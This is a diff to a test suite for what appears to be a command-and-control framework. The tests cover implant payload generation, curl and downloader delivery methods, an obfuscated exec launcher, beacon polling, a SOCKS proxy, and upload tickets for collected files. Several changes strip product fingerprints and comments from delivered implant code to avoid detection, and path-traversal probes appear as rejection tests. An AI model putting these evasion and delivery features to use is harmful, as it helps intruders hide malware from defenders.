@@ -112,7 +112,24 @@ def test_payload_generation_strips_comments_and_methods(client):
     assert set(record["methods"]) >= {"direct_echo", "curl", "short_downloader"}
     assert "'\"'\"'" not in record["methods"]["direct_echo"]
     assert "'\"'\"'" not in record["methods"]["short_downloader"]
-    download = client.get(f"/p/{record['token']}")
+    from fastapi.testclient import TestClient
+    from server_core.payload_server import create_payload_app
+    payload_app = create_payload_app(client.app.state.runtime.settings.runtime_dir)
+    payload_web = TestClient(payload_app)
+    assert client.get(f"/p/{record['token']}").status_code == 404
+    assert payload_web.get("/health").status_code == 401
+    assert payload_web.get("/health").content == b""
+    assert payload_web.get("/").status_code == 401
+    assert payload_web.get("/").content == b""
+    assert payload_web.get("/not-a-payload-path").status_code == 401
+    assert payload_web.get("/not-a-payload-path").content == b""
+    assert payload_web.get("/p/does-not-exist").status_code == 401
+    assert payload_web.get("/p/does-not-exist").content == b""
+    for bad_path in ("/p/../etc/passwd", "/p/%2e%2e%2fetc%2fpasswd", "/p/..%2f..%2fetc%2fpasswd"):
+        response = payload_web.get(bad_path)
+        assert response.status_code == 401
+        assert response.content == b""
+    download = payload_web.get(f"/p/{record['token']}")
     assert download.status_code == 200
     source = download.text
     assert "#" not in "\n".join(line for line in source.splitlines() if line.lstrip().startswith("#"))
@@ -576,7 +593,11 @@ def test_payload_uses_dh_material_and_launcher(client):
     }).json()["data"]
     assert "dh_prime" in record and "dh_server_pub" in record
     assert "key_b64" not in record
-    launcher = client.get(f"/p/{record['token']}").text
+    from fastapi.testclient import TestClient
+    from server_core.payload_server import create_payload_app
+    payload_web = TestClient(create_payload_app(client.app.state.runtime.settings.runtime_dir))
+    assert client.get(f"/p/{record['token']}").status_code == 404
+    launcher = payload_web.get(f"/p/{record['token']}").text
     assert launcher.startswith("import base64,zlib;exec(")
     encoded = re.search(r'b64decode\(["\']([^"\']+)', launcher).group(1)
     source = zlib.decompress(base64.b64decode(encoded)).decode("utf-8")
@@ -795,14 +816,14 @@ def test_poll_request_cache_returns_same_task_batch(client):
         "task_ack": [],
         "heartbeat": {"current": 2, "fast_interval": 2, "slow_interval": 15},
     }
-    sealed = seal(key, __import__("json").dumps(inner).encode(), b"pyexec2-implant")
+    sealed = seal(key, __import__("json").dumps(inner).encode(), b"channel-in")
     request = {"payload_token": token, "data": base64.b64encode(sealed).decode()}
     first = runtime.transport_poll(request)
     second = runtime.transport_poll(request)
     assert first == second
     import json
-    first_inner = json.loads(open_seal(key, base64.b64decode(first["data"]), b"pyexec2-server"))
-    second_inner = json.loads(open_seal(key, base64.b64decode(second["data"]), b"pyexec2-server"))
+    first_inner = json.loads(open_seal(key, base64.b64decode(first["data"]), b"channel-out"))
+    second_inner = json.loads(open_seal(key, base64.b64decode(second["data"]), b"channel-out"))
     assert first_inner["request_id"] == "req-cache-test"
     assert [item["task_id"] for item in first_inner["tasks"]] == [item["task_id"] for item in second_inner["tasks"]]
     assert len(first_inner["tasks"]) == 2
@@ -822,3 +843,282 @@ def test_udp_fragment_packets_fit_mtu_and_roundtrip():
         assert item["c"] == f"{zlib.crc32(chunk) & 0xffffffff:08x}"
         chunks[item["i"]] = chunk
     assert b"".join(chunks[i] for i in range(len(chunks))) == raw
+
+
+def test_onboarding_rules_are_encrypted_and_dynamic(client):
+    runtime = client.app.state.runtime
+    manager = runtime.onboarding
+    rules = manager.list_rules()
+    assert rules == []
+    added = manager.add_rule({
+        "name": "temporary onboarding rule",
+        "type": "ip_allow",
+        "pattern": r"^127\.0\.0\.1$",
+        "enabled": True,
+    })
+    assert any(item["id"] == added["id"] for item in manager.list_rules())
+    updated = manager.update_rule(added["id"], {"name": "updated onboarding rule", "enabled": False})
+    assert updated["name"] == "updated onboarding rule"
+    manager.delete_rule(added["id"])
+    assert all(item["id"] != added["id"] for item in manager.list_rules())
+    encrypted = manager.store.path.read_bytes()
+    assert b"updated onboarding rule" not in encrypted
+    assert b"temporary onboarding rule" not in encrypted
+
+
+def test_onboarding_stage2_token_must_be_registered(client):
+    runtime = client.app.state.runtime
+    token = "stage2-not-registered"
+    runtime.active_payloads[token] = {
+        "id": "pl_stage2_test",
+        "token": token,
+        "beacon_id": "stage2beacon",
+        "_onboarding_instance": True,
+    }
+    try:
+        runtime._payload_for_token(token)
+    except Exception as exc:
+        assert "not registered" in str(exc)
+    else:
+        raise AssertionError("unregistered onboarding token was accepted")
+
+    runtime.onboarding.store.update(lambda data: data.setdefault("registrations", {}).__setitem__("reg_gate", {
+        "registration_id": "reg_gate",
+        "instance_token": token,
+        "beacon_id": "stage2beacon",
+        "status": "online",
+    }))
+    assert runtime._payload_for_token(token)["beacon_id"] == "stage2beacon"
+
+
+def test_onboarding_split_plugins_compose_one_probe(client):
+    manager = client.app.state.runtime.onboarding
+    plugins = [meta.get("name") for meta in client.app.state.runtime.plugins.list("server") if meta.get("manifest", {}).get("onboarding")]
+    assert "onboard_ip" in plugins
+    assert "onboard_cpu" in plugins
+    assert "onboard_ip" in plugins
+    assert manager._rules() == []
+    probe_rules = [
+        {"id": "cpu-test", "name": "cpu", "plugin": "onboard_cpu", "allow_pattern": "", "deny_pattern": "", "threshold_operator": ">=", "threshold_value": 2, "enabled": True},
+        {"id": "mem-test", "name": "memory", "plugin": "onboard_memory", "allow_pattern": "", "deny_pattern": "", "threshold_operator": ">=", "threshold_value": 1024, "enabled": True},
+    ]
+    probe = manager._probe_code_for_rules(probe_rules)
+    assert "def probe_onboard_cpu" in probe["code"]
+    assert "__run_validation_probes" in probe["code"]
+    assert len(probe["probes"]) == len({rule["plugin"] for rule in probe_rules})
+    result = manager._evaluate_rules([
+        {"id": "ip-test", "name": "ip", "plugin": "onboard_ip", "allow_pattern": "^192\\.168\\.", "deny_pattern": "^10\\.", "enabled": True},
+    ], {}, "192.168.1.10")
+    assert result["ok"] is True
+    assert result["checks"][0]["plugin"] == "onboard_ip"
+
+
+def test_local_web_backend_requires_path_token(tmp_path):
+    from fastapi.testclient import TestClient
+    from clients.web_backend import create_local_app
+
+    cfg = tmp_path / "web.json"
+    cfg.write_text('{"server":"http://127.0.0.1:18080","token":"local-secret"}', encoding="utf-8")
+    app = create_local_app("http://127.0.0.1:18080", "local-secret", str(cfg), web_gate_token="gate-token")
+    web = TestClient(app)
+    for path in ("/", "/wrong/", "/api/config", "/gate-tokenx/api/config"):
+        response = web.get(path, follow_redirects=False)
+        assert response.status_code == 401
+        assert response.content == b""
+    assert web.get("/gate-token/api/config").json() == {"server": "http://127.0.0.1:18080"}
+    assert web.get("/api/config", headers={"referer": "http://127.0.0.1:61323/gate-token/"}).status_code == 200
+
+
+def test_registration_payload_exposes_all_delivery_methods(client):
+    headers = {"Authorization": "Bearer test-token"}
+    listener = client.post("/api/action", headers=headers, json={"action": "listener.create", "args": {"protocol": "tcp", "host": "127.0.0.1", "port": 19061, "public_host": "127.0.0.1"}})
+    assert listener.status_code == 200
+    listener_id = listener.json()["data"]["id"]
+    response = client.post("/api/action", headers=headers, json={"action": "payload.generate_registration", "args": {"listener_id": listener_id, "name": "registration-delivery", "max_instances": 2, "fast_interval": 5, "slow_interval": 30, "finish_delay": 5, "jitter": 0.2, "max_concurrent_tasks": 8}})
+    assert response.status_code == 200
+    record = response.json()["data"]
+    assert set(record["methods"]) == {"direct_echo", "short_downloader", "curl"}
+    assert all(record["methods"][name] for name in ("direct_echo", "short_downloader", "curl"))
+    obfuscated = client.post("/api/action", headers=headers, json={"action": "payload.obfuscate", "args": {"payload_id": record["id"], "method": "short_downloader", "enabled": True}})
+    assert obfuscated.status_code == 200
+    data = obfuscated.json()["data"]
+    assert data["obfuscated_methods"]["short_downloader"] is True
+    assert data["methods"]["short_downloader"] != record["methods"]["short_downloader"]
+
+
+def test_proxy_credentials_are_configurable_and_required(client):
+    runtime = client.app.state.runtime
+    proxy = runtime.proxy
+    proxy.configure(port=19088, username="socks-user", password="socks-pass")
+    assert proxy.info()["username"] == "socks-user"
+    assert proxy.info()["password"] == "socks-pass"
+    assert proxy.check_credentials("socks-user", "socks-pass") == (True, "")
+    assert proxy.check_credentials("socks-user:beacon-1", "socks-pass") == (True, "beacon-1")
+    assert proxy.check_credentials("wrong-user", "socks-pass")[0] is False
+    assert proxy.check_credentials("socks-user", "wrong-pass")[0] is False
+    headers = {"Authorization": "Bearer test-token"}
+    started = client.post("/api/action", headers=headers, json={"action": "proxy.start", "args": {"port": 19088, "username": "socks-user", "password": "socks-pass"}})
+    assert started.status_code == 200
+    data = started.json()["data"]
+    assert data["username"] == "socks-user"
+    assert data["password"] == "socks-pass"
+    stopped = client.post("/api/action", headers=headers, json={"action": "proxy.stop", "args": {}})
+    assert stopped.status_code == 200
+
+
+def test_protocol_transport_is_injected_per_payload(client):
+    runtime = client.app.state.runtime
+    manager = runtime.onboarding
+    bootstrap = manager._bootstrap_source({"protocol": "udp"})
+    assert "pyexec" not in bootstrap.lower()
+    assert "generated implants" not in bootstrap.lower()
+    assert "_onboard_udp" in bootstrap
+    assert "_ONBOARD_TRANSPORTS" in bootstrap
+    assert "_onboard_udp" in bootstrap
+    assert "_onboard_tcp" not in bootstrap
+    assert "_onboard_http" not in bootstrap
+    assert "_onboard_dns" not in bootstrap
+
+    headers = {"Authorization": "Bearer test-token"}
+    listener = client.post("/api/action", headers=headers, json={"action": "listener.create", "args": {"protocol": "tcp", "host": "127.0.0.1", "port": 19063, "public_host": "127.0.0.1"}})
+    listener_id = listener.json()["data"]["id"]
+    from server_core.payload_builder import PayloadBuilder
+    payload = PayloadBuilder(runtime).generate(listener_id=listener_id, name="transport-scope")
+    source = runtime.active_payloads[payload["token"]]["_source"]
+    assert "pyexec" not in source.lower()
+    assert "generated implants" not in source.lower()
+    assert "CONFIG = {" not in source
+    assert "127.0.0.1" not in source
+    assert "19063" not in source
+    assert "_EncryptedConfig" in source
+    assert '_transport_tcp' in source
+    assert '_transport_udp' not in source
+    assert '_transport_http' not in source
+    assert '_transport_dns' not in source
+
+
+def test_delivered_plugin_sources_have_no_product_fingerprint(client):
+    from pathlib import Path
+    root = Path(__file__).resolve().parent.parent
+    for path in sorted((root / "implant_plugins").rglob("*.py")):
+        assert "pyexec" not in path.read_text(encoding="utf-8").lower(), path
+    runtime = client.app.state.runtime
+    for meta in runtime.plugins.list("server"):
+        manifest = meta.get("manifest") or {}
+        if not manifest.get("onboarding"):
+            continue
+        module = runtime.plugins.load_module("server", meta["name"])
+        code = module.probe_code() if callable(getattr(module, "probe_code", None)) else ""
+        assert "pyexec" not in str(code).lower(), meta["name"]
+
+
+def test_sanitizer_removes_comments_and_docstrings_but_preserves_strings():
+    from server_core.code_sanitizer import strip_comments
+    source = '''"""module docstring"""
+# module comment
+value = "keep # inside"
+triple = '"""string value"""'
+assigned = """assigned triple
+value"""
+"""standalone triple string"""
+def func():
+    """function docstring"""
+    return "keep # in return"
+'''
+    result = strip_comments(source)
+    sanitized = result.source
+    assert "module docstring" not in sanitized
+    assert "module comment" not in sanitized
+    assert "standalone triple string" not in sanitized
+    assert "function docstring" not in sanitized
+    assert 'keep # inside' in sanitized
+    assert '"""string value"""' in sanitized
+    assert 'assigned triple' in sanitized
+    assert 'keep # in return' in sanitized
+    assert result.removed_tokens >= 4
+
+
+def test_all_delivered_code_is_comment_and_docstring_clean(client):
+    import ast
+    import io
+    import tokenize
+    from pathlib import Path
+    from server_core.code_sanitizer import strip_comments
+
+    def assert_clean(source: str):
+        tokens = list(tokenize.generate_tokens(io.StringIO(source).readline))
+        assert not [tok for tok in tokens if tok.type == tokenize.COMMENT]
+        tree = ast.parse(source)
+        for node in ast.walk(tree):
+            if isinstance(node, ast.Expr) and isinstance(node.value, ast.Constant) and isinstance(node.value.value, str):
+                raise AssertionError("standalone string/docstring remains")
+
+    runtime = client.app.state.runtime
+    manager = runtime.onboarding
+    assert_clean(manager._bootstrap_source({"protocol": "tcp"}))
+    probe = manager._probe_code_for_rules([
+        {"id": "cpu", "name": "cpu", "plugin": "onboard_cpu", "allow_pattern": "", "deny_pattern": "", "threshold_operator": ">=", "threshold_value": 2, "enabled": True},
+    ])
+    assert_clean(probe["code"])
+    root = Path(__file__).resolve().parent.parent
+    for path in sorted((root / "implant_plugins").rglob("*.py")):
+        assert_clean(strip_comments(path.read_text(encoding="utf-8"), filename=str(path)).source)
+
+
+def test_file_transfer_store_and_61325_routes(tmp_path):
+    from fastapi.testclient import TestClient
+    from server_core.file_manager import FileTransferStore
+    from server_core.payload_server import create_payload_app
+
+    store = FileTransferStore(tmp_path)
+    ticket = store.create_ticket(direction="upload", beacon_id="beacon-test", source_ip="127.0.0.1", allowed_ips=["*"], max_bytes=1024)
+    assert len(ticket["token"]) == 10
+    assert len(ticket["url_path"].split("/u/")[1].rstrip("/")) == 10
+    app = create_payload_app(tmp_path)
+    web = TestClient(app, base_url="http://127.0.0.1")
+    uploaded = web.put(ticket["url_path"], headers={"X-File-Name": "collected.bin"}, content=b"file-transfer-test-data")
+    assert uploaded.status_code == 200
+    artifacts = store.list_artifacts()
+    assert artifacts and artifacts[0]["name"] == "collected.bin"
+    assert artifacts[0]["storage_filename"] == "collected.bin.file"
+    assert len(artifacts[0]["storage_folder"]) == 10
+    artifact = artifacts[0]
+    download = store.create_ticket(
+        direction="download",
+        beacon_id="beacon-test",
+        source_ip="127.0.0.1",
+        allowed_ips=["*"],
+    )
+    assert download["url_path"].startswith("/d/")
+    download_url = download["url_path"] + f'{artifact["storage_folder"]}/{artifact["storage_filename"]}'
+    response = web.get(download_url)
+    assert response.status_code == 200
+    assert response.content == b"file-transfer-test-data"
+    for bad in ("/", "/health", "/u/not-a-token/", "/d/not-a-token/x/y.file"):
+        response = web.get(bad)
+        assert response.status_code == 401
+        assert response.content == b""
+
+    limited = store.create_ticket(direction="upload", allowed_ips=["*"], max_uses=2, ttl_seconds=600)
+    for index in range(2):
+        response = web.put(limited["url_path"], headers={"X-File-Name": f"limited-{index}.bin"}, content=b"x")
+        assert response.status_code == 200
+    response = web.put(limited["url_path"], headers={"X-File-Name": "limited-final.bin"}, content=b"x")
+    assert response.status_code == 401
+    assert response.content == b""
+    limited_record = next(item for item in store.list_tickets() if item["id"] == limited["ticket_id"])
+    assert limited_record["used_count"] == 2
+    assert limited_record["max_uses"] == 2
+    assert limited_record["invalid"] is True
+
+    unlimited = store.create_ticket(direction="upload", allowed_ips=["*"], max_uses=0, ttl_seconds=30)
+    assert unlimited["expires_at"] > 0
+    for index in range(3):
+        response = web.put(unlimited["url_path"], headers={"X-File-Name": f"unlimited-{index}.bin"}, content=b"x")
+        assert response.status_code == 200
+
+    permanent = store.create_ticket(direction="upload", allowed_ips=["*"], max_uses=0, ttl_seconds=0)
+    assert permanent["expires_at"] == 0
+    for index in range(2):
+        response = web.put(permanent["url_path"], headers={"X-File-Name": f"permanent-{index}.bin"}, content=b"x")
+        assert response.status_code == 200
